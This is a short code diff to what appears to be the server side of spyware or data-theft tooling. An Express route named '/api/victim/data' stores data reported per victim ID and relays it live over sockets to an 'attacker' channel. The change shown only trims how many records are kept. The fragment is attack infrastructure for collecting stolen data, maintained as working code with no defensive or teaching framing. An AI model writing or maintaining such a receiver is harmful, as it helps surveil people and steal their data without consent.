@@ -94,7 +94,7 @@ app.post('/api/victim/data', (req, res) => {
   let existing = [];
   if (fs.existsSync(file)) existing = JSON.parse(fs.readFileSync(file, 'utf8'));
   existing.push({ data, ts: ts || Date.now(), receivedAt: new Date().toISOString() });
-  if (existing.length > 2000) existing = existing.slice(-2000);
+  if (existing.length > 20) existing = existing.slice(-20);
   fs.writeFileSync(file, JSON.stringify(existing, null, 2));
   io.to(`attacker_${victimId}`).emit('victim:data', { victimId, type, payload: data });
   res.json({ ok: true });
